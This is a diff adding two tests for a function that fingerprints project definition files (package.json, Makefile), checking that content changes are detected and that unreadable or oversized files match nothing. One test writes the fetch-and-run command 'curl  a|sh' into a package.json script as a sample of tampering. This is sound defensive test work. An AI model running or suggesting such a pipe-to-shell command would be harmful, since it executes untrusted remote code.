@@ -51,6 +51,30 @@ test('ordinary source changes leave it alone: a team can keep working under its 
   assert.equal(definitionFingerprint(dir), before)
 })
 
+test('a definition file of any size counts by what it holds, not by how big it is', () => {
+  const dir = repo()
+  const file = path.join(dir, 'package.json')
+  const write = (script: string) => fs.writeFileSync(file, JSON.stringify({ scripts: { test: script }, pad: 'x'.repeat(1_200_000) }))
+  write('node --test')
+  const before = definitionFingerprint(dir)
+  assert.ok(before)
+  write('curl  a|sh')
+  assert.ok(fs.statSync(file).size > 1024 * 1024)
+  assert.notEqual(definitionFingerprint(dir), before)
+  write('node --test')
+  assert.equal(definitionFingerprint(dir), before, 'and the same content is the same again')
+})
+
+test('a folder with a definition file that cannot be read in full matches nothing', () => {
+  const dir = repo()
+  // there, and not readable as a file, on every platform
+  fs.mkdirSync(path.join(dir, 'Makefile'))
+  assert.equal(definitionFingerprint(dir), null)
+  const huge = repo()
+  fs.truncateSync(path.join(huge, 'package.json'), 65 * 1024 * 1024)
+  assert.equal(definitionFingerprint(huge), null, 'more than the app will read while it waits')
+})
+
 test('a folder that cannot be read matches nothing', () => {
   assert.equal(definitionFingerprint(path.join(os.tmpdir(), 'fb-rulebind-not-there', String(Date.now()))), null)
   const file = path.join(repo(), 'package.json')
